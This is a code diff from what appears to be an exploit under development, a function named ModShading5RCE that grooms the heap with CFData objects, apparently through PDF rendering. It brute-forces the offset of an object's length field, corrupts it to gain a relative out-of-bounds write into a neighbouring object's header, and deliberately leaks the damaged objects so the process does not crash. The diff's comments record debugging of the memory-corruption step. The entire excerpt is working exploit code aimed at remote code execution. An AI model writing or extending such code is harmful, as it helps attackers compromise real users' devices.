@@ -519,10 +519,23 @@ NSString *ModShading5RCE(void) {
         { 256, 64, 256 }, { 64, 136, 1024 }, { 8, 136, 2816 },
     };
     int ng = (int)(sizeof geo / sizeof geo[0]);
-    uintptr_t len_offs[] = { 0x10, 0x18, 0x20 };
+    // Candidate offsets for _length.  The first three are the classic CFData
+    // layout; the rest are derived from the _bytes offset the groom actually
+    // MEASURED (bytes_off, +40 on this build) - writing at +0x10 changed
+    // CFDataGetBytePtr, which proves +0x10 is not _length on this object.
+    uintptr_t len_offs[8];
+    int nlo = 0;
+    len_offs[nlo++] = 0x10;
+    len_offs[nlo++] = 0x18;
+    len_offs[nlo++] = 0x20;
+    if (bytes_off >= 8)  len_offs[nlo++] = (uintptr_t)bytes_off - 8;
+    len_offs[nlo++] = (uintptr_t)bytes_off;
+    len_offs[nlo++] = (uintptr_t)bytes_off + 8;
+    len_offs[nlo++] = 0x28;
+    len_offs[nlo++] = 0x30;
     int corrupted = 0; uintptr_t good_len_off = 0;
 
-    for (int li = 0; li < 3 && !corrupted; li++) {
+    for (int li = 0; li < nlo && !corrupted; li++) {
         for (int gi = 0; gi < ng && !corrupted; gi++) {
             // Per-iteration trace: the loop is 3 offsets x 6 geometries = 18
             // render_pdf calls, each of which can fault, and without a line per
@@ -574,9 +587,21 @@ NSString *ModShading5RCE(void) {
         }
     }
     if (!corrupted) {
-        for (int i = 0; i < n; i++) { CFRelease(datas[i]); free(exts[i]); }
+        // Verdict FIRST, cleanup SECOND - and never release the victim.  We
+        // already wrote 0x00000001FFFFFFFF into one of its pointer slots, so
+        // CFRelease on it faults and the process dies before the verdict is
+        // ever printed (that is exactly what happened: all 18 iterations ran,
+        // then nothing).  Leak the corrupted objects deliberately.
+        AvePost([NSString stringWithFormat:@"112611 RCE VERDICT: length corruption FAILED "
+                  "on all %d offsets x %d geometries", nlo, ng]);
+        for (int i = 1; i < n; i++) { CFRelease(datas[i]); free(exts[i]); }
         return @"112611 RCE: length corruption FAILED on all offsets/geometries";
     }
+    AvePost([NSString stringWithFormat:@"112611 RCE VERDICT: LENGTH CORRUPTED via d0+%#llx "
+              "-> CFDataGetLength=%ld", (unsigned long long)good_len_off,
+              (long)CFDataGetLength(d0)]);
+    // Leak everything from here on: the victim's header is deliberately broken.
+    for (int i = 1; i < n; i++) { CFRelease(datas[i]); }
 
     // relative write: d0's byte view now spans d1's header
     int64_t delta = (int64_t)d1_addr - (int64_t)d0_bytes;
